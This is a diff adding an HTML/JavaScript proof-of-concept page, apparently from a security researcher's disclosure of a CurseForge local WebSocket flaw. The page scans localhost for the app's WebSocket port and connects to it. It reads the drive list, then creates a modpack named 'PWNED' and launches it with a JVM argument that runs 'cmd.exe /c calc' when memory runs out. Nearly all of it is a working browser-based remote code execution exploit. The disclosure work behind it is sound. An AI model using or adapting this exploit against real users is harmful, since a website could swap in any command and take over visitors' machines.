@@ -1,0 +1,229 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<title>CurseForge WebSocket Demo</title>
+<style>
+    body {
+        font-family: monospace;
+        background: #f9f9f9;
+        color: #222;
+        padding: 30px 20px;
+        text-align: center;
+    }
+    h1 { font-size: 28px; margin-bottom: 10px; }
+    button {
+        background: #0077cc;
+        color: white;
+        border: none;
+        padding: 10px 20px;
+        margin: 5px;
+        border-radius: 4px;
+        cursor: pointer;
+        font-size: 14px;
+    }
+    button:hover { background: #005fa3; }
+    pre {
+        background: #fff;
+        padding: 15px;
+        border: 1px solid #ddd;
+        border-radius: 6px;
+        white-space: pre-wrap;
+        text-align: left;
+        max-width: 800px;
+        margin: 20px auto;
+        height: 300px;
+        overflow-y: auto;
+        box-shadow: 0 2px 6px rgba(0,0,0,0.03);
+    }
+    img {
+        max-width: 250px;
+        border-radius: 8px;
+        box-shadow: 0 4px 12px rgba(0, 0, 0, 0.08);
+        margin: 20px auto;
+        display: block;
+    }
+</style>
+</head>
+<body>
+
+<h1>CurseForge WebSocket Demo</h1>
+<p class="subtext">Tested locally against the vulnerable version of CurseForge. View the full writeup <a href="http://elliott.diy/blog/curseforge">here</a>.</p>
+<img src="https://i.imgur.com/bVDgicu.gif" alt="Seal">
+<div>
+    <button onclick="sendCommand('minecraftGetDefaultLocation')">Get Minecraft Location</button>
+    <button onclick="sendCommand('getDrives')">Get Drives</button>
+    <button onclick="sendCommand('injectCalc')">Inject Calc</button>
+    <button onclick="scanWebSocketPort()">Scan for WebSocket Port</button>
+    <span id="wsPortStatus"></span>
+</div>
+
+<div>
+</div>
+
+<div id="scan-timer" style="font-size:1.5em; margin:1em 0;"></div>
+
+<pre id="log"></pre>
+
+<script type="module">
+    import { enhancedScan } from './curseforgeScanner.js';
+
+    let ws;
+    let idCounter = 1;
+    let wsPort = 54382; // random port I used during testing as you can manually set what CurseAgent uses
+    const log = document.getElementById('log');
+    const wsPortStatus = document.getElementById('wsPortStatus');
+
+    function print(msg) {
+        log.textContent += (log.textContent ? '\n' : '') + msg;
+        log.scrollTop = log.scrollHeight;
+        console.log(msg);
+    }
+
+    function connect() {
+        if (ws) {
+            ws.close();
+        }
+        print(`Connecting to ws://127.0.0.1:${wsPort}/CurseForge ...`);
+        ws = new WebSocket(`ws://127.0.0.1:${wsPort}/CurseForge`);
+
+        ws.onopen = () => print('[SUCCESS] Connection established.');
+        ws.onmessage = (event) => {
+            try {
+                const data = JSON.parse(event.data);
+                print(`[RECV] ${JSON.stringify(data, null, 2)}`);
+            } catch (e) {
+                print(`[RECV] ${event.data}`);
+            }
+        };
+        ws.onclose = () => print('[INFO] Connection closed.');
+        ws.onerror = (err) => print(`[ERROR] WebSocket error: ${err}`);
+
+    }
+
+    function sendCommand(command, args = {}) {
+        if (!ws || ws.readyState !== WebSocket.OPEN) {
+            print('[ERROR] WebSocket not connected.');
+            return;
+        }
+
+        let payload;
+        if (command === 'getDrives') {
+            payload = {
+                type: 'method',
+                name: 'getDrives',
+                args: []
+            };
+        } else if (command === 'minecraftGetDefaultLocation') {
+            payload = {
+                type: 'method',
+                name: 'minecraftGetDefaultLocation',
+                args: []
+            };
+        } else if (command === 'injectCalc') {
+            // create the modpack first to get the guid
+            const createMessage = {
+                "args": [{
+                    "GameId": 432,
+                    "Name": "PWNED",
+                    "Author": "My creation",
+                    "GameVersion": "1.21.8",
+                    "ModloaderVersionString": "forge-58.0.1",
+                    "ProfileImagePath": null,
+                    "InstallSource": 0,
+                    "ModsToInstall": [],
+                    "GroupId": null
+                }],
+                "type": "method",
+                "name": "createModpack"
+            };
+
+            ws.send(JSON.stringify(createMessage));
+            print(`[SEND] ${JSON.stringify(createMessage, null, 2)}`);
+
+            const handleResponse = (event) => {
+                const response = JSON.parse(event.data);
+                if (response.data && response.data.game && response.data.game.guid) {
+                    const guid = response.data.game.guid;
+                    print(`GUID: ${guid}`);
+                    // Now launch the instance with malicious Java args and the guid from earlier
+                    const launchPayload = {
+                        "args": [{
+                            "MinecraftInstanceGuid": guid,
+                            "ResolutionWidth": 1024,
+                            "ResolutionHeight": 768,
+                            "LauncherVisibility": "Close",
+                            "LauncherType": "Classic",
+                            "AdditionalJavaArguments": '-XX:MaxMetaspaceSize=16m -XX:OnOutOfMemoryError=\"cmd.exe /c calc\"'
+                        }],
+                        "type": "method",
+                        "name": "minecraftTaskLaunchInstance"
+                    };
+
+                    ws.send(JSON.stringify(launchPayload));
+                    print(`[SEND] ${JSON.stringify(launchPayload, null, 2)}`);
+
+                    ws.removeEventListener('message', handleResponse);
+                }
+            };
+
+            ws.addEventListener('message', handleResponse);
+        } else {
+            payload = {
+                type: command,
+                id: `demo-${idCounter++}`,
+                data: args,
+            };
+        }
+
+        print(`[SEND] ${JSON.stringify(payload, null, 2)}`);
+        ws.send(JSON.stringify(payload));
+    }
+
+
+    async function scanWebSocketPort() {
+        print('[INFO] Starting CurseForge WebSocket port scan...');
+        wsPortStatus.textContent = 'Scanning...';
+        const scanStartTime = Date.now();
+
+        try {
+            const controller = new AbortController();
+            const foundPorts = await enhancedScan({
+                signal: controller.signal,
+            });
+            // janky as hell way to get the port that CurseAgent is using
+            const scanDuration = (Date.now() - scanStartTime) / 1000;
+            print(`[INFO] Scan finished in ${scanDuration.toFixed(2)}s.`);
+
+            if (foundPorts.length > 0) {
+                wsPort = foundPorts[0];
+                wsPortStatus.textContent = `Found at ${wsPort}`;
+                print(`[SUCCESS] Found CurseForge WebSocket at port: ${wsPort}`);
+                print(`[INFO] Automatically connecting to port ${wsPort}...`);
+                connect();
+            } else {
+                wsPortStatus.textContent = 'Not found';
+                print('[ERROR] CurseForge WebSocket port not found after scan.');
+            }
+        } catch (error) {
+            const scanDuration = (Date.now() - scanStartTime) / 1000;
+            print(`[ERROR] Scan failed after ${scanDuration.toFixed(2)}s: ${error.message}`);
+            wsPortStatus.textContent = 'Scan failed';
+        }
+    }
+
+
+
+    window.sendCommand = sendCommand;
+    window.scanWebSocketPort = scanWebSocketPort;
+    print('[INFO] Waiting for WebSocket port...');
+</script>
+<div class="footer">
+    Please note: due to the required port scanning, this PoC must be run in a Chromium-based browser.<br>
+    It has been tested and confirmed working on both Chrome and Edge.<br>
+    <a href="https://elliott.diy" target="_blank">elliott.diy</a> •
+    <a href="https://github.com/elliott-diy" target="_blank">GitHub</a>
+</div>
+
+</body>
+</html>
